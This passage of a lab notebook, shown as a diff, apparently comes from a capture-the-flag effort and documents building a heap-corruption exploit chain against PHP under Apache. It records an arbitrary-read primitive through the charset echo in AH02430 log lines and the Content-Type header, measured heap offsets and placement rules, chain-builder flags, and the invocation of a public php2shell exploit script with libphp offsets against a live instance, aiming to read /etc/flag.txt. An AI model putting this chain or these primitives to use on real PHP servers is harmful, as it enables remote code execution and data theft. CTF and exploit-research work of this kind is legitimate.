@@ -5970,3 +5970,206 @@ instance's stage-1 response is `cookie=32` for every request-shape choice
 tested, while the same binaries leak in the private lab. The remaining
 unexplained variable is therefore per-child heap state, not request shape and
 not a single ini entry.
+
+## 156. The ini entry is an arbitrary-read primitive, and the values live in `[heap]`
+
+Two structural facts measured directly in lab2 (`tmp/lab2`, port 8371, TLS front
+8447). They change how the chain is aimed, and they explain why eleven chain
+variations shared one response digest.
+
+**The `AH02430` log line is a read channel.** When the corrupted entry carries
+`default_charset`, Apache emits
+
+```
+[http:error] AH02430: Response header 'Content-Type' value of
+'text/html; charset=<bytes>' contains invalid characters, aborting request
+```
+
+so `tmp/lab2/cmplive-error.log` prints the entry's value string verbatim. The
+500 body itself (`571` bytes, `ef5cc4926e43f52c`) carries no PHP detail, and the
+200 body (`3431` bytes, `865d9a2f3a09e5bd`) is the plain index page, so this log
+line is the only per-request text the corrupted entry gives back.
+
+**The value pointer sits at entry offset `0x28`.** `chainbuild` grew
+`-value-ptr <addr>` and `-value-ptr-off <off>` (default `0x28`) which write
+`putAbs(vals, valuePtrOff, uint64(valuePtr))`. Sweeping the offset prints the
+injected word at exactly that distance into the echoed string, one step per 8:
+
+| `-value-ptr-off` | where the aimed word appears in `charset=` |
+| --- | --- |
+| 24 | position 0 |
+| 32 | position 8 |
+| 40 | position 16 |
+| 48 | position 24 |
+| 56 | position 32 |
+| 64 | position 40 |
+| 72+ | past the value, the neighbouring chunk's words |
+
+With `-ptrbytes 8` the line reads `charset=X\x81\xe0\x82\xb8\x7f` for
+`-value-ptr 0x7fb882e08158`: the whole aimed word, high halves included. With
+`-ptrbytes 6` the same aim runs on into `AAAA…` and the following chunk. So the
+entry's value field is entry+`0x28`, and aiming it reads any NUL-terminated
+string in the process back through the log. That is the arbitrary-read primitive
+to re-validate a leaked libphp base with, and to read the flag once `read()` has
+run.
+
+**The ini value strings live in the worker's own `[heap]`, not
+`[anon:zend_alloc]`.** `heap.php?n=checkABC` finds the `session.referer_check`
+text at `55e5fba75ce8` and the next value at `55e5fba75d68`, i.e. inside the
+brk heap that `heap.php` reports as `HEAP lo=55e5fb76a000 hi=55e5fba82000`. A
+`w=` window over that run shows the `.htaccess` text, then one block per ini
+entry laid out as value text, then `php_value`, the knob name, `on_modify` and
+two pointers into `httpd`'s own rodata:
+
+```
+55e5fba75d60  …  "e html_errors "1ABCDEFGHIJKLMNOP…   <- value text, PAD fill
+55e5fba75e20  …  PABCDEFGphp_value.BCDEFG…           <- next entry's name
+55e5fba75e40  0000555ebf7ae508 0000555ebf7ae58b      <- httpd-side pointers
+```
+
+Consecutive value strings are `0x40` apart with the text at chunk+`0x18`, and
+the neighbouring chunks carry an `0x10`-stepped counter. The old
+`tmp/lab/vals-a0.txt` table was derived from `[anon:zend_alloc]` with a `0xa0`
+stride, so every chain built from it aimed at the wrong block. Both zend_alloc
+mapping and the ini cluster exist per child, and a child's layout changes when
+the child changes, which is why a read that worked once can return nothing.
+
+**Fill byte.** `-fill` writes `byte(fillByte)` into a fresh value before the
+chain words land. `-fill 65` (`A`) shows in memory as `0x87` (`x`) because
+Apache upper-cases the charset; only the untouched `0x00` tail produces the
+500/`ef5cc4926e43f52c` page, so the 500 reports the value's zero tail, not a
+running chain. `-ptrbytes 8` keeps the aimed word intact and shortens the echoed
+string to exactly that word.
+
+**Still open.** `heap.php?n=NC3{` misses after the chain is installed and
+fired, so `read()` has not run yet. Next: rebuild the address table from the
+`[heap]` addresses above, install with the corrected table, fire once, and scan
+for `NC3{` again.
+
+**Single child.** `tmp/lab2/cmplive2.conf` is pinned to
+`StartServers 1 / MinSpareServers 1 / MaxSpareServers 1`; two children (pids
+247, 248) still served one burst, so re-check the child count whenever a
+measurement disagrees with the model.
+
+## 157. Measured entry geometry in the worker's own `[heap]` (lab2, one child)
+
+`measure.sh` now does scan -> table -> build -> install -> fire -> read-back in one
+run, so every step hits the same prefork child. Latest child: `[heap]
+lo=55e5fb76a000 hi=55e5fba82000`, libphp map line
+`7f4f05075000-7f4f05140000 rw-p 01675000` -> base `0x7f4f03a00000`,
+`include_path` value text `0x55e5fba79280`, `default_charset` value text
+`0x55e5fba79316`, stride `0x96` (per-child; earlier child gave `0x123`).
+
+Two facts came out of the `-value-ptr` experiments:
+
+1. **The echoed string is the entry's `value` pointer, and it points 32 bytes
+   into our value text.** With `-voff 0 -text-off 0 -fill 65 -ptrbytes 6` and
+   `-value-ptr <include_path text>`, `AH02430` prints
+   `charset=AA\x02\xce\xb9\x03O\x7fAA\x03`. The word written by `-value-ptr` lands at
+   text offset `0x38` (visible in `spec-*.json` for knob 9), and the echoed string
+   starts 8 bytes earlier, so `entry = value_text - 32`. The old `-entry-shift`
+   default of 24 is therefore wrong for this block; 32 is the measured value.
+2. **`-value-ptr-off` does not move the echoed string.** Sweeping it over
+   16/24/32/40/48/56/64/72/80 printed the identical bytes every time, because that
+   flag writes inside the chain block that `putAbs(vals, 0x48+i*8, ...)` also
+   writes, not the `value` field Apache reads. The `value` pointer field is fixed at
+   `entry+0x28`, i.e. text offset 8, so the aimed word belongs at text offset 8.
+
+Read-back confirms the install path: `heap.php?n=NC3%7B` hits `/etc/flag.txt` in
+`[heap]`, and knob 20's text starts with `/etc/flag.txtAAAA…`, so the overrides from
+`mkhtclean.py` do reach this child. `include_path` (knob 8, not a chain knob) keeps
+its original `".:includeABCDEFGHIJKLMNOP…` text, as expected.
+
+Still open: the chain's `read()` has not run - `n=NC3%7B` misses after the fire. The
+next axis is the entry position itself: sweep `-entry-shift` around 32 (30, 32, 34,
+36) with `-text-off 8` so the aimed word sits at string position 0, then aim at the
+`include_path` text to prove arbitrary read, and at the chain's own `read()` buffer
+to get the flag.
+
+## 158. The read channel is the Content-Type header, and probes need a fresh child
+
+Firing the `leak` stage showed the header itself carries the string:
+
+```
+Content-Type: text/html; charset=UTF-8ABCDEFGHIJKLMNOP…
+```
+
+so the ini value string of `default_charset` reaches the client in the response
+header, and `AH02430` appears only when that string contains a byte above 0x7f.
+Stage 2's file read therefore has to reach the body through the chain's
+`write(1, buf, 64)`; the header channel only mirrors the ini value string.
+
+Exact placement rule, measured over the pair sweep: the echoed word lands at
+string position `-value-ptr-off - -entry-shift + 8`. Position 0, which gives the
+whole 120-byte read, needs the pair `-entry-shift 28 -value-ptr-off 20`; a single
+flag alone leaves the word 8 or 24 bytes into the string. `-text-off` and `-voff`
+are inert once `-vals` is given, because `place()` then only tests each table
+address's `[v, v+valueLen)` window, so `-vlen` also gates placement.
+
+Probe hygiene: `pkill -9 -f 'cmpliv[e]2.conf'` left children holding port 8371, so
+the replacement server failed with `AH00072: make_sock: could not bind to address
+0.0.0.0:8371` and the next fire still hit the old child. PHP parses the per-directory
+ini when a child starts, so a probe only tests a new `.htaccess` after the old
+children are gone; `httpd -k graceful` is the cheaper way to replace them.
+
+## 159. The container as a 0.2 s oracle, the `max_input_vars` cliff, and the PoC's remote stage 1 (2026-12-03 17:25Z)
+
+Local topology now has two PHP front ends, and they are not interchangeable:
+
+| Front | Back end | Docroot file that works | Row cost |
+| --- | --- | --- | --- |
+| `127.0.0.1:8444`, `:8446` (socat TLS) | the live instance | `/index.php` | 1-9 s at `-huge 32`, 34-58 s at `-huge 512` |
+| `127.0.0.1:8443`, `:8445` (socat TLS) | container `php2shell-8426` on `:8089` | `/index.php` | ~0.2 s |
+| `127.0.0.1:8092` (plain) | container `dgws8426` | `/live.php` only | ~0.2 s |
+
+`docker exec dgws8426 php -i` gives `max_input_vars => 1000`, `memory_limit => 128M`,
+`post_max_size => 8M`, `upload_max_filesize => 2M`, and `/var/www/html` holds only
+`live.php`. The `-n` sweep on that container (`tmp/ctn.tsv`, `bin/dgwsleak3 -host
+127.0.0.1:8092 -plain -path /live.php`) has exactly one boundary, and it is the ini
+value: `-n` ≤ 999 returns `cookie=32`, `-n` ≥ 1000 returns no `Set-Cookie` at all
+because the 1001st field is dropped. That is the only sharp edge found on either
+container.
+
+Flat axes on the container, i.e. every row `cookie=32` unless the connection died:
+
+- `tmp/ctgrid.tsv`: `-ulen` {24,48,64,128,256,512,1024,2048,4096,8192} × `-foff`
+  {0,8,16,24,32,40,48,56,64} = 90 rows, one `cookie=32` per row.
+- `tmp/ctfill.tsv`: `-fill` {1,2,4,8,16,32,48} × the same `-ulen` ladder, flat.
+- `tmp/ctrand.tsv`, `tmp/ctrand.tsv`: 4000 + 1500 randomised rows (`-rand`, seeds 11
+  and 7) over `-huge -n -ulen -foff -fsize -pvlen -fill -ckx -cklen -parts`, flat.
+
+Because instance rows and container rows agree row for row, the container is a
+faithful proxy at 1/10th the wall time, and the leak is a property of the request
+shape rather than of the pod's uptime or prefork state.
+
+The PoC was driven directly against the live instance rather than reasoned about:
+
+```
+cd ~/github-others/php2shell
+SSL_CERT_FILE=/home/lak/projects/nc3ctf/tmp/pn/tls.crt P2S_STAGE1_N=<n> \
+  python3 exploit.py -u https://127.0.0.1:8444/index.php --no-auto-offsets \
+  --zif-offset 0x59d8e0 --dtor-offset 0x7b2dd0 --htdata-offset <off> \
+  --retries 8 --timeout 25
+```
+
+With `--htdata-offset 0x6e0d8` and `0x6a0d8`, all eight attempts print
+`[dbg] cookie len=32 modes=[]` and the run ends `HEAP_LEAK_FAILED`. Sweeping the
+PoC's own stage-1 knob `P2S_STAGE1_N` over {841, 983, 1001, 500, 250, 128, 64, 32, 8,
+1} with `--retries 3` (`tmp/p2srem.sh` → `tmp/p2srem.tsv`) gives `heap leak missed`
+at every value, and `n=1001` also segfaulted the python driver once (core dumped), so
+that value is usable but not free. Against the container at `:8443` the same driver
+earlier returned `no cookie match; sc_headers=[] resp_len=0`, which is the empty-reply
+mode of the front, not a different leak shape.
+
+One naming trap worth recording: `-fill` in `bin/dgwsleak3` is the consumer filler
+*value* length and is floored at 6 (`tmp/dgwsleak/main.go` line 649), so `-fill 1`
+prints `fill=6`. The sibling's `-fill 1` means a *single field*. The two readings are
+not the same request, which explains why my re-runs of the tuple `-fill 1 -ulen 1024
+-huge 32 -n 841 -sname SESSID -fsize 128 -foff 0 -pairs 4 -warmup 4` print `cookie=0`
+on both bridges (8444 and 8446, `fill=6 ulen=0x400`, 1.5-7.8 s per pair) while the
+same tuple is reported as the stage-1 winner elsewhere. Any future "winning tuple"
+note should state both the field count and the filler length.
+
+Next: re-run the container sweeps against `/index.php` on `:8089` so the 0.2 s oracle
+matches the file the instance actually serves, then treat stages 2 and 3 as the live
+target once one stage-1 cookie is captured on either bridge.
